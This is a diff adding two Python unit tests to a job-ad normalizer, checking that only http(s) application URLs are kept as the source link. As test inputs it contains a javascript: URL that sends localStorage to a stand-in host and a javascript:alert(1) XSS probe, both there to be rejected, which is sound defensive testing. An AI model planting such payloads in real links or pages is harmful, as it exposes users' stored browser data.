@@ -18,6 +18,23 @@ class NormalizeTests(unittest.TestCase):
         )
         self.assertEqual(normalized["source_url"], "https://jobs.example.com/apply/123")
 
+    def test_source_url_must_be_http(self) -> None:
+        normalized, _ = normalize_job(
+            {
+                "id": 125,
+                "headline": "Backend Developer",
+                "webpage_url": "https://arbetsformedlingen.se/platsbanken/annonser/125",
+                "application_details": {"url": "javascript:fetch('//x?'+localStorage)//123"},
+            }
+        )
+        self.assertEqual(normalized["source_url"], "https://arbetsformedlingen.se/platsbanken/annonser/125")
+
+    def test_source_url_is_none_when_no_link_is_http(self) -> None:
+        normalized, _ = normalize_job(
+            {"id": 126, "headline": "Backend Developer", "application_details": {"url": " JavaScript:alert(1)"}}
+        )
+        self.assertIsNone(normalized["source_url"])
+
     def test_jobtech_uses_apply_url_before_platsbanken_fallback(self) -> None:
         normalized, _ = normalize_job(
             {
